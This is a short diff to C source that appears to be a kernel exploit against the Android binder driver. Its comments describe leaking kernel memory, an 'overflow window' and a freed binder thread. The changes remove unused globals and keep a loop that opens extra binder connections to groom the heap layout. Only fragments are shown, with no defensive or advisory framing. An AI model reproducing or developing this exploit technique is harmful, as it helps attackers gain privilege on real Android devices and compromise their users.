@@ -93,9 +93,6 @@ static u64 g_leak_start = 0;   /* where the overflow window begins */
 /* A second, untouched binder connection. get_service() on a connection opened
  * after the big leak fails on this device, but one opened at startup works, so
  * the writer connection is prepared before any leaking happens. */
-static int  g_wfd = -1;
-static void *g_wmap = MAP_FAILED;
-static u32  g_whandle = 0;
 static volatile int *go;
 
 static u8 *p32(u8 *p, u32 v){ memcpy(p,&v,4); return p+4; }
@@ -349,11 +346,11 @@ int main(int argc, char **argv){
      * binder client, so the page around our freed thread is mostly untouched;
      * on the device dozens of procs are alive and the proc lands a few KB into
      * the window. Holding a handful of extra procs makes the layout comparable. */
-    int keep[24]; int nkeep = 0;
+    int nkeep = 0;
     for (int i = 0; i < 24; i++){
         int fd = open_binder();
         if (fd < 0) break;
-        keep[nkeep++] = fd;
+        nkeep++;
     }
     fprintf(LOG, "holding %d extra binder procs\n", nkeep); fflush(LOG);
 
